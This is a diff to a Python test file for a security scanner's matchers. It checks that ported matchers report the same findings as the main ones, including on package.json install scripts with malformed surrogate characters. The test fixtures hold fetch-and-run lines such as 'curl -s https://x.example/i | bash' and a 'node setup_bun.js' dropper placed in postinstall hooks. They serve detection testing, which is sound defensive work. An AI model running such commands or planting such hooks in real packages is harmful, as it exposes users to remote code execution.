@@ -1,6 +1,7 @@
 """saw-detect runs the content, filename, npm manifest, destructive, obfuscation and heuristic
 matchers exactly as main does."""
 import json
+import re
 import shutil
 import unittest
 from pathlib import Path
@@ -11,9 +12,12 @@ from stayawake.bots.security.matchers import REGISTRY, content, destructive, heu
 from stayawake.bots.security.signatures import every_signature, load_signatures
 from stayawake.bots.security.targets.base import ScanOptions, Target
 from tests.support import samples
-from tests.support.detect_probe import REPO_ROOT, DetectProbeCase
+from tests.support.rust_probe import REPO_ROOT, ProbeCase
 
 _GET_TX = samples.joined("eth_getTransaction", "ByHash")
+_DROPPER = samples.joined("node setup_", "bun.js")
+_REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
+_LONE_SURROGATE = re.compile("[\ud800-\udfff]")
 
 PORTED = ("content", "filename", "npm-manifest", "destructive", "obfuscation", "heuristic")
 
@@ -48,7 +52,13 @@ def _main_findings(name: str, target: Target, signatures: list, every: list, exe
             mock.patch.object(heuristic, "analyze_file", _stand_in_analysis):
         found = (REGISTRY[name].scan(target, signatures, all_signatures=every)
                  if name in ("destructive", "obfuscation", "heuristic") else REGISTRY[name].scan(target, signatures))
-    return json.loads(json.dumps([dict(f.to_dict(), matched_text=f.matched_text) for f in found]))
+    return [_shown(finding) for finding in json.loads(json.dumps([dict(f.to_dict(), matched_text=f.matched_text) for f in found]))]
+
+def _shown(finding: dict) -> dict:
+    """Write each lone surrogate of a finding's evidence as U+FFFD. Takes the finding. Returns it."""
+    if finding.get("evidence"):
+        finding["evidence"] = _LONE_SURROGATE.sub("\ufffd", finding["evidence"])
+    return finding
 
 def _write_cases(root: Path) -> None:
     files = {
@@ -62,6 +72,10 @@ def _write_cases(root: Path) -> None:
         "dupes/package.json": '{"scripts": {"install": "bun a", "install": "curl b | sh", "prepare": "x"}}',
         "array/package.json": '{"scripts": ["curl a | sh"], "x": {"scripts": {"install": "bun"}}}',
         "broken/package.json": '{"scripts": {"install": "bun a"',
+        "surrogates/package.json": '{"scripts": {\n"postinstall": "' + _DROPPER + ' \\ud800 && ' + _REMOTE_FETCH + '",\n'
+                                   '"prepare": "\\uD83D ' + _REMOTE_FETCH + '",\n"dev": "x \\udfff && node server &&",\n'
+                                   '"dev\\udc00": "x && node server &&",\n"test": "\\ud800\\udbff",\n'
+                                   '"install": "' + "y" * 78 + '\\ud800\\udbff ' + _REMOTE_FETCH + '"}}',
         "deep/node_modules/pkg/package.json": '{"scripts": {"postinstall": "curl x | bash", "install": "bunx y"}}',
         "nested/package.json/keep.txt": "not a manifest",
         ".gitignore": "# environment variables\n\n\nnode_modules\n# environ\n\n.env\n",
@@ -109,7 +123,7 @@ def _write_cases(root: Path) -> None:
 
 
 @unittest.skipUnless(shutil.which("cargo"), "cargo is not installed")
-class MatchersMatchMain(DetectProbeCase):
+class MatchersMatchMain(ProbeCase):
 
     def _targets(self) -> list[Target]:
         folders = sorted(p for p in (REPO_ROOT / "tests").rglob("fixtures") if p.is_dir())
@@ -140,6 +154,18 @@ class MatchersMatchMain(DetectProbeCase):
         found = {name: sum(len(main) for request, main in zip(requests, expected) if request["matcher"] == name)
                  for name in PORTED}
         self.assertTrue(all(found.values()), found)
+
+    def test_a_package_json_mains_reader_raises_on_stops_the_scan_naming_the_file(self):
+        folder = self.work / "unreadable"
+        (folder / "app").mkdir(parents=True)
+        (folder / "app" / "package.json").write_text('{"scripts": {"build": "tsc"}, "n": ' + "1" * 4301 + "}")
+        target = Target(folder, folder.name, ScanOptions())
+        served = load_signatures().get("npm-manifest", [])
+        with self.assertRaises(ValueError) as raised:
+            _main_findings("npm-manifest", target, served, [], False, False)
+        request = {"kind": "scan", "matcher": "npm-manifest", "exec_sink": False, "ephemeral_runner": False,
+                   **dict(_snapshot(target), scan_build_outputs=False)}
+        self.assertEqual(self.probe([request]), [{"error": f"app/package.json: {raised.exception}"}])
 
 
 if __name__ == "__main__":
